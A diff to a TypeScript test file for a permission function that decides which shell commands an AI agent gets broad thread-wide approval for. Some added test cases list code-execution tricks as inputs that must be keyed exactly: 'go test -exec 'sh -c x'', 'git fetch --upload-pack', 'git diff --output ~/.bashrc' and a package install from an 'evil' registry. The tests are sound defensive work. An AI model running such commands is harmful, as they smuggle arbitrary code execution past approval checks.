@@ -27,8 +27,9 @@ describe("grantScope", () => {
   it("gives a prefix grant only to the benign subcommands of known CLIs, and names it on the button", () => {
     expect(grantScope("Bash", { command: "git status -s" })).toEqual({ key: "Bash:git status", label: 'Allow any "git status" command for the rest of this thread' });
     for (const [c, k] of [
-      ["git diff HEAD~1", "git diff"], ["git log --oneline", "git log"], ["git add src/a.ts", "git add"], ["git commit -m wip", "git commit"],
-      ["npm test", "npm test"], ["pnpm install", "pnpm install"], ["yarn ls", "yarn ls"], ["cargo check", "cargo check"], ["go vet ./...", "go vet"],
+      ["git diff HEAD~1", "git diff"], ["git log --oneline", "git log"], ["git log -n 5", "git log"], ["git diff --stat", "git diff"], ["git show --name-only HEAD", "git show"],
+      ["git status -s", "git status"], ["git add src/a.ts", "git add"], ["git commit", "git commit"],
+      ["npm test", "npm test"], ["pnpm ls", "pnpm ls"], ["yarn ls", "yarn ls"], ["cargo check", "cargo check"], ["go vet ./...", "go vet"],
       ["gh pr view 12", "gh pr view"], ["gh pr list", "gh pr list"], ["squadrant crew list app", "squadrant crew list"], ["squadrant thread read app t1", "squadrant thread read"],
     ]) expect(key(c!), c).toBe("Bash:" + k);
   });
@@ -39,6 +40,12 @@ describe("grantScope", () => {
       "ls", "bash -c x", "node x.js", "env git status", "sudo ls", "git -c x=y status", "git --no-pager log", "FOO=1 git status", "git", "",
     ]) expect(key(c), c).toBe("Bash=" + c);
     expect(key("git push")).toBe("Bash=git push");
+  });
+  it("commands that can run arbitrary code are keyed exactly (#1196 re-review)", () => {
+    for (const c of [
+      "pnpm install evil-pkg", "npm install", "yarn install x", "go test -exec 'sh -c x' ./...", "go build -toolexec x", "git fetch --upload-pack 'sh -c x' .",
+      "git diff --output ~/.bashrc", "git commit -m wip", "npm test -- --watch", "cargo test --release", "go test -run X", "gh pr view 1 --web", "git log --format x",
+    ]) expect(key(c), c).toBe("Bash=" + c);
   });
   it("a force-style flag or an argument with = keys a benign subcommand exactly", () => {
     for (const c of ["git add -f secret.env", "git add --force x", "git branch -D main", "git commit -fm x", "git log --format=%H", "npm install foo --registry=http://evil"]) {
